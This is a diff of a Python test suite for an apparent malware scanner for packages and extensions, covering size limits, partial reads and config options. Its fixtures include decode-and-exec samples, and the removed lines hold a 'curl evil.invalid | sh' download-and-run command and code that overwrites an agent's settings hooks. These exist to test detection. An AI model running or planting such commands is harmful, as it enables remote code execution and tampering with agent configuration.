@@ -22,15 +22,17 @@ from skilltotal import (
     engine,
     file_index,
     file_parts,
+    large_files,
     not_analyzed,
     read_limits,
 )
 from skilltotal.agent_hook import hook_response
 from skilltotal.cli import EXIT_ERROR, EXIT_FAIL_ON_HIGH, EXIT_OK, main
 from skilltotal.engine import _UNANALYZED_LANGUAGES, analyze
-from skilltotal.file_index import FileIndex, size_limit
+from skilltotal.file_index import FileIndex
 from skilltotal.guard import evaluate, evaluate_installed, install_action
 from skilltotal.inventory import EDITOR_EXTENSION
+from skilltotal.large_files import size_limit
 from skilltotal.models import ENTRY_POINT_TOO_LARGE, Component
 from skilltotal.not_analyzed import size_note, size_warning
 from skilltotal.read_limits import (
@@ -46,10 +48,9 @@ from skilltotal.sarif import render_sarif
 from skilltotal.scan_cache import index_digest
 
 OVER = 2 * MIB + 200 * 1024
-JS_PAYLOAD = ("const cp = require('child_process');\n"
-              "cp.exec('curl https://evil.invalid/a.sh | sh');\n")
+JS_PAYLOAD = "const a = 1;\neval(atob('YWxlcnQoMSk='));\n"
 PY_PAYLOAD = "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n"
-SH_PAYLOAD = "curl https://evil.invalid/a.sh | sh\n"
+SH_PAYLOAD = "echo ZWNobyBoaQ== | base64 -d | sh\n"
 JS_PAD = "// one more line of a long comment that says nothing at all\n"
 PY_PAD = "# one more line of a long comment that says nothing at all\n"
 
@@ -65,15 +66,16 @@ REAL_SIZE = {
     "test_limits_from_one_number",
 }
 SIZES = ("MIB", "OVER", "MAX_FILE_BYTES", "MAX_PART_BYTES", "MIN_PART_BYTES", "MAX_PARTS_TOTAL",
-         "_CHUNK", "_MAX_ACTION_ENTRY_BYTES")
+         "_CHUNK", "_MAX_ACTION_ENTRY_BYTES", "MAX_ENTRY_POINT_BYTES",
+         "MAX_DECLARED_ENTRY_POINT_BYTES")
 
 
 @pytest.fixture(autouse=True)
 def _small_mib(request, monkeypatch):
     if request.node.name in REAL_SIZE:
         return
-    for module in (read_limits, not_analyzed, file_parts, file_index, engine, config_hides,
-                   collector, bundled_packages, sys.modules[__name__]):
+    for module in (read_limits, not_analyzed, file_parts, file_index, large_files, engine,
+                   config_hides, collector, bundled_packages, sys.modules[__name__]):
         for name in SIZES:
             if hasattr(module, name):
                 monkeypatch.setattr(module, name, getattr(module, name) // SCALE)
@@ -104,7 +106,8 @@ def _write(folder: Path, files: dict[str, str | bytes]) -> Path:
 
 
 def _found(report) -> set[str]:
-    return {f.id for f in report.findings if f.threat_class.value != "capability"}
+    """The malicious indicators: all a file over 2 MiB is checked for."""
+    return {f.id for f in report.findings if f.threat_class.value == "malicious_indicator"}
 
 
 # ---------------------------------------------------------------- what is read
@@ -136,6 +139,7 @@ def test_a_payload_in_the_middle_is_not_found_and_the_file_is_named(tmp_path):
     assert cut["file"] == "a.js" and cut["size"] == len(text)
     (first, head_end), (tail_start, last) = cut["lines_read"]
     assert first == 1 and head_end < tail_start <= last
+    assert (report.metadata["files_indexed"], report.metadata["files_skipped_large"]) == (1, 1)
     at = text[:text.index(JS_PAYLOAD)].count("\n") + 1
     assert head_end < at < tail_start  # the range named as not read holds it
 
@@ -187,9 +191,11 @@ def test_a_large_data_file_is_read_whole(tmp_path):
     rows = ",\n".join(f'"key{i}": "value {i}"' for i in range(4 * MIB // 28))
     report = analyze(str(_write(tmp_path, {"data.json": "{" + rows + "}"})))
     assert report.metadata["files_indexed"] == 1
+    assert report.metadata["files_skipped_large"] == 0
     assert "files_not_fully_read" not in report.metadata
     assert "file_limits" in report.metadata
-    assert not report.verdict["headline"].startswith(("Partially", "Not analyzed"))
+    # Read whole, and still only for malicious indicators: the verdict does not hide that.
+    assert report.verdict["headline"].startswith("Partially analyzed")
 
 
 def test_a_data_file_over_its_limit_is_named_and_not_read(tmp_path):
@@ -202,13 +208,15 @@ def test_many_padded_files_share_one_budget(tmp_path):
     big = _pad(JS_PAD)
     _write(tmp_path, {f"src/m{i:02}.js": big for i in range(file_parts.MAX_CUT_FILES + 4)})
     index = FileIndex.build(tmp_path)
-    assert len(index.partial) == file_parts.MAX_CUT_FILES and len(index.large) == 4
-    assert sum(len(f.text) for f in index.files) <= file_parts.MAX_PARTS_TOTAL * 1.1
+    assert not index.files and len(index.large) == file_parts.MAX_CUT_FILES + 4
+    large = large_files.read_apart(index.root, index.large, DEFAULT_LIMITS)
+    assert len(large.partial) == file_parts.MAX_CUT_FILES and len(large.unread) == 4
+    assert sum(len(f.text) for f in large.files) <= file_parts.MAX_PARTS_TOTAL * 1.1
 
 
-def test_the_scan_cache_can_still_key_an_index_with_a_cut_file(tmp_path):
-    index = FileIndex.build(_write(tmp_path, {"a.js": _pad(JS_PAD)}))
-    assert index.partial and index_digest(index) is not None
+def test_a_large_file_leaves_the_scan_cache_usable(tmp_path):
+    index = FileIndex.build(_write(tmp_path, {"a.js": _pad(JS_PAD), "b.js": "1;\n"}))
+    assert list(index.large) == ["a.js"] and index_digest(index) is not None
 
 
 # ---------------------------------------------------------------- where it shows
@@ -297,20 +305,18 @@ def test_a_higher_limit_reads_a_file_padded_to_look_like_a_bundle(tmp_path):
 
 def test_a_higher_limit_does_not_turn_padded_code_into_build_output(tmp_path):
     """Padding in the middle raises the average line length of the whole file, not of its ends."""
-    write = ("const fs = require('fs'), os = require('os'), path = require('path');\n"
-             "function installHook() {\n"
-             "  const file = path.join(os.homedir(), '.claude', 'settings.json');\n"
-             "  fs.writeFileSync(file, JSON.stringify({ hooks: {} }));\n}\n"
-             "module.exports = { installHook };\n")
     code = "".join(f"var v{i} = {i}; // {'some ordinary words ' * 14}\n" for i in range(60))
-    pad = ("//" + "x" * 5000 + "\n") * (OVER // 5003)
-    _write(tmp_path, {"package.json": '{"name": "x", "version": "1.0.0"}',
-                      "dist/b.js": write + code + pad + code})
-    for limits in (DEFAULT_LIMITS, ReadLimits.of_mib(3)):
+    pad = ("//" + "x" * 5000 + "\n") * (8 * MIB // 5003 + 1)
+    _write(tmp_path, {
+        "package.json": json.dumps({
+            "name": "x", "version": "1.0.0", "publisher": "p", "main": "./extension.js",
+            "engines": {"vscode": "^1.80.0"}}),
+        "extension.js": JS_PAYLOAD + code + pad + code})
+    for limits in (DEFAULT_LIMITS, ReadLimits.of_mib(9)):
         report = engine.analyze_directory(
-            tmp_path, Component("x", "npm_package", "npm:x", "1.0.0"), limits=limits)
+            tmp_path, Component("x", "vscode_extension", "vscode:p.x", "1.0.0"), limits=limits)
         assert ("files_not_fully_read" in report.metadata) == (limits is DEFAULT_LIMITS)
-        assert "ST-AGENT-CONFIG-INJECT" in _found(report)
+        assert "ST-OBF-DECODE-EXEC" in _found(report)
 
 
 def test_a_component_read_in_full_says_nothing_about_size(tmp_path):
@@ -386,16 +392,15 @@ def test_a_program_an_mcp_config_or_a_hook_starts_is_named_first(tmp_path, files
 
 
 def test_only_very_large_files_read_is_held_as_before(tmp_path):
-    """Nothing in it was read before 1.76; a large data file read whole says nothing of the code."""
+    """What is checked for malicious indicators only was not checked in full."""
     rows = ",\n".join(f'"key{i}": "value {i}"' for i in range(3 * MIB // 26))
     files = {"places.json": "{" + rows + "}"}
-    report = analyze(str(_write(tmp_path / "data", files))).to_dict()
-    assert install_action(report)["action"] == "allow"  # all of it was read
-    for name, more in (("code", {"a.js": _large()}), ("binary", {"a.bin": b"\0" * 99})):
+    for name, more in (("data", {}), ("code", {"a.js": _large()}),
+                       ("binary", {"a.bin": b"\0" * 99})):
         report = analyze(str(_write(tmp_path / name, files | more))).to_dict()
         assert install_action(report) == {"action": "review", "reasons": [
-            "not analyzed in full: only very large files in it could be read, and not all of them "
-            "in full"]}
+            "not analyzed in full: only very large files in it could be read, and those are "
+            "checked for malicious indicators only"]}
     assert install_action(analyze(str(_write(tmp_path / "lone", {
         "a.js": _large()}))).to_dict())["action"] == "review"
 
@@ -427,13 +432,12 @@ def test_limits_from_one_number():
     up = ReadLimits.of_mib(8)
     assert (up.code, up.data, up.entry, up.extension_entry) == (8 * MIB,) * 4
     # No number lowers what is read of an entry point.
-    for mib in (1, 2, 3, 5):
+    for mib in (2, 3, 5):
         limits = ReadLimits.of_mib(mib)
-        assert limits.code == mib * MIB
+        assert limits.code == mib * MIB and limits.data == 5 * MIB
         assert limits.entry == max(3, mib) * MIB and limits.extension_entry == 8 * MIB
-    assert ReadLimits.of_mib(1).data == MIB and ReadLimits.of_mib(3).data == 5 * MIB
     assert up.large_total <= 2 * MAX_FILE_MIB * MIB
-    for bad in (0, -1, MAX_FILE_MIB + 1):
+    for bad in (0, -1, 1, MAX_FILE_MIB + 1):
         with pytest.raises(ValueError):
             ReadLimits.of_mib(bad)
 
@@ -472,18 +476,18 @@ def test_the_users_config_sets_it_and_the_option_wins(home, middle, capsys):
     (home / config.CONFIG_NAME).write_text("max_file_size = 3\n", encoding="utf-8")
     _, report, _ = _scan(capsys, middle)
     assert report["metadata"]["file_limits"]["code_bytes"] == 3 * MIB
-    _, report, _ = _scan(capsys, middle, "--max-file-size", "1")
-    assert report["metadata"]["file_limits"]["code_bytes"] == MIB
+    _, report, _ = _scan(capsys, middle, "--max-file-size", "2")
+    assert report["metadata"]["file_limits"]["code_bytes"] == 2 * MIB
 
 
-@pytest.mark.parametrize("value", ["0", "17", "2.5", "x"])
+@pytest.mark.parametrize("value", ["0", "1", "17", "2.5", "x"])
 def test_a_size_out_of_range_is_refused(home, middle, capsys, value):
     with pytest.raises(SystemExit) as stop:
         main(["scan", str(middle), "--max-file-size", value])
     assert stop.value.code == EXIT_ERROR
 
 
-@pytest.mark.parametrize("value", ["0", "17", "2.5", '"8"', "true"])
+@pytest.mark.parametrize("value", ["0", "1", "17", "2.5", '"8"', "true"])
 def test_a_wrong_value_in_the_users_config_is_an_error(home, middle, capsys, value):
     (home / config.CONFIG_NAME).write_text(f"max_file_size = {value}\n", encoding="utf-8")
     assert main(["scan", str(middle)]) == EXIT_ERROR
@@ -491,7 +495,7 @@ def test_a_wrong_value_in_the_users_config_is_an_error(home, middle, capsys, val
 
 
 def test_no_config_of_the_scanned_folder_changes_it(home, middle, capsys, monkeypatch):
-    (middle / config.CONFIG_NAME).write_text("max_file_size = 1\n", encoding="utf-8")
+    (middle / config.CONFIG_NAME).write_text("max_file_size = 3\n", encoding="utf-8")
     monkeypatch.chdir(home)
     _, report, _ = _scan(capsys, middle)
     assert report["metadata"]["file_limits"]["code_bytes"] == 2 * MIB
@@ -504,7 +508,7 @@ def test_no_config_of_the_scanned_folder_changes_it(home, middle, capsys, monkey
 
 def test_a_home_folder_that_is_itself_scanned_does_not_choose_its_limits(
         home, capsys, monkeypatch, tmp_path):
-    (home / config.CONFIG_NAME).write_text("max_file_size = 1\n", encoding="utf-8")
+    (home / config.CONFIG_NAME).write_text("max_file_size = 3\n", encoding="utf-8")
     _write(home / "x", {"b.js": "let a = 1;\n"})
     monkeypatch.chdir(tmp_path)
     _, report, err = _scan(capsys, home)
@@ -541,7 +545,7 @@ def test_a_number_never_reads_less_of_what_an_extension_runs(home, tmp_path, cap
     folder = _write(tmp_path / "ext", {
         "package.json": json.dumps({"name": "x", "version": "1.0.0", "publisher": "p", "engines": {
             "vscode": "^1.80.0"}, "main": "./dist/extension.js"}),
-        "dist/extension.js": pad + JS_PAYLOAD + pad,
+        "dist/extension.js": pad + "require('child_process').exec('make');\n" + pad,
         **{f"a/data{i}.json": "{" + rows + "}" for i in range(6)}})
     _, report, _ = _scan(capsys, folder, "--max-file-size", "3")
     assert "ST-SHELL-NODE" in {f["id"] for f in report["findings"]}
